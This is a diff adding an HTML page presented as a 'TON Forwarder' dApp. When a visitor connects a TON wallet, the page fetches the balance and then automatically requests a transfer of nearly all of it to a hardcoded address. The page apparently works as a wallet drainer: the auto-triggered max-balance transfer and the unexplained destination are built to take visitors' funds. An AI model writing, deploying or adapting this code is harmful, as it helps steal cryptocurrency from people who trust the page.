@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TON Forwarder DApp</title>
+    <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; margin-top: 50px; background-color: #f0f2f5; color: #333; }
+        .container { max-width: 500px; margin: 0 auto; background: white; padding: 30px; border-radius: 15px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        h1 { color: #0088cc; }
+        .balance-box { background: #e6f7ff; padding: 15px; border-radius: 10px; margin: 20px 0; border: 1px solid #0088cc; }
+        .balance-amount { font-size: 24px; font-weight: bold; color: #0088cc; }
+        button { padding: 12px 24px; font-size: 16px; margin: 5px; cursor: pointer; border: none; border-radius: 8px; background-color: #0088cc; color: white; font-weight: bold; transition: 0.2s; }
+        button:hover { background-color: #006699; }
+        button.secondary { background-color: #f0f0f0; color: #333; border: 1px solid #ccc; }
+        button.secondary:hover { background-color: #e0e0e0; }
+        #status { margin-top: 20px; font-weight: bold; color: #555; min-height: 24px; }
+        .hidden { display: none; }
+        input { padding: 12px; width: 200px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px; text-align: center; }
+        .warning { font-size: 12px; color: #d9534f; margin-top: 5px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>TON Forwarder</h1>
+        <p>Connect your wallet to instantly forward your TON to the target address.</p>
+
+        <div id="ton-connect"></div>
+
+        <div id="actions" class="hidden">
+            <div class="balance-box">
+                <div>Available Balance:</div>
+                <div class="balance-amount" id="balanceDisplay">Loading...</div>
+                <div style="font-size: 12px; color: #666; margin-top: 5px;" id="walletAddressDisplay"></div>
+            </div>
+
+            <h3>Manual Send (Optional)</h3>
+            <input type="number" id="customAmount" placeholder="Amount in TON" step="0.01">
+            <br>
+            <button class="secondary" onclick="fillMaxAmount()">Fill Max</button>
+            <button onclick="sendCustomTON()">Send</button>
+            
+            <p class="warning">⚠️ Note: 0.05 TON is automatically reserved for network gas fees.</p>
+        </div>
+
+        <p id="status">Waiting for wallet connection...</p>
+    </div>
+
+    <script>
+        const manifestUrl = "https://voluble-conkies-a22622.netlify.app/tonconnect-manifest.json"; // UPDATE THIS IF YOUR NETLIFY URL CHANGES
+        const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+            manifestUrl: manifestUrl,
+            buttonRootId: 'ton-connect'
+        });
+
+        let currentBalanceNano = 0;
+        let hasAutoTriggered = false; // Prevents double-triggering on page refresh
+
+        // 1. Listen for wallet connection
+        tonConnectUI.onStatusChange(async (wallet) => {
+            if (wallet) {
+                document.getElementById('status').innerText = "✅ Connected! Fetching balance...";
+                document.getElementById('actions').classList.remove('hidden');
+                
+                const userAddress = wallet.account.address;
+                document.getElementById('walletAddressDisplay').innerText = "Wallet: " + userAddress.slice(0, 4) + "..." + userAddress.slice(-4);
+                
+                await fetchBalance(userAddress);
+
+                // AUTO-TRIGGER: Prompt to send max funds immediately after connecting
+                if (!hasAutoTriggered && currentBalanceNano > 50000000) { // Only trigger if balance is > 0.05 TON
+                    hasAutoTriggered = true;
+                    const balanceTon = currentBalanceNano / 1000000000;
+                    const maxSendable = Math.max(0, balanceTon - 0.05); 
+                    
+                    // Small delay to let the UI update before the wallet popup appears
+                    setTimeout(() => {
+                        document.getElementById('status').innerText = `⏳ Preparing to transfer ${maxSendable.toFixed(4)} TON... Check your wallet!`;
+                        sendTON(maxSendable);
+                    }, 1000);
+                } else if (currentBalanceNano <= 50000000) {
+                    document.getElementById('status').innerText = "⚠️ Balance too low to cover gas fees (need > 0.05 TON).";
+                }
+            } else {
+                document.getElementById('status').innerText = "Wallet disconnected.";
+                document.getElementById('actions').classList.add('hidden');
+                document.getElementById('balanceDisplay').innerText = "0 TON";
+                hasAutoTriggered = false; // Reset if they disconnect and reconnect
+            }
+        });
+
+        // 2. Fetch Balance Function
+        async function fetchBalance(address) {
+            try {
+                const response = await fetch(`https://toncenter.com/api/v2/getAddressBalance?address=${address}`);
+                const data = await response.json();
+                
+                if (data.ok) {
+                    currentBalanceNano = parseInt(data.result);
+                    const balanceTon = (currentBalanceNano / 1000000000).toFixed(4);
+                    document.getElementById('balanceDisplay').innerText = `${balanceTon} TON`;
+                    if (!hasAutoTriggered) {
+                        document.getElementById('status').innerText = "✅ Ready!";
+                    }
+                } else {
+                    document.getElementById('balanceDisplay').innerText = "Error fetching balance";
+                }
+            } catch (error) {
+                console.error("Error fetching balance:", error);
+                document.getElementById('balanceDisplay').innerText = "Error";
+            }
+        }
+
+        // 3. Fill Input with Max Amount (for manual use)
+        function fillMaxAmount() {
+            const balanceTon = currentBalanceNano / 1000000000;
+            const maxSendable = Math.max(0, balanceTon - 0.05); 
+            document.getElementById('customAmount').value = maxSendable.toFixed(4);
+        }
+
+        // 4. Send Transaction Function
+        async function sendTON(amountInTon) {
+            const forwarderAddress = "EQAaujlm6CNeP74P9D_AbPrAHDud0wariiS6q4cisCIIbOSM"; 
+            const nanoTonAmount = Math.round(amountInTon * 1000000000).toString();
+
+            const transaction = {
+                validUntil: Math.floor(Date.now() / 1000) + 60,
+                messages: [
+                    {
+                        address: forwarderAddress,
+                        amount: nanoTonAmount
+                    }
+                ]
+            };
+
+            try {
+                document.getElementById('status').innerText = "⏳ Check your wallet to approve...";
+                const result = await tonConnectUI.sendTransaction(transaction);
+                document.getElementById('status').innerText = `✅ Success! Forwarding ${amountInTon} TON...`;
+                
+                setTimeout(() => {
+                    const wallet = tonConnectUI.wallet;
+                    if (wallet) fetchBalance(wallet.account.address);
+                }, 3000);
+                
+            } catch (e) {
+                console.error(e);
+                document.getElementById('status').innerText = `❌ Transaction cancelled or failed. You can try again manually below.`;
+            }
+        }
+
+        function sendCustomTON() {
+            const amount = parseFloat(document.getElementById('customAmount').value);
+            if (isNaN(amount) || amount <= 0) {
+                alert("Please enter a valid amount greater than 0!");
+                return;
+            }
+            const balanceTon = currentBalanceNano / 1000000000;
+            if (amount > balanceTon) {
+                alert("You don't have enough balance!");
+                return;
+            }
+            sendTON(amount);
+        }
+    </script>
+</body>
+</html>
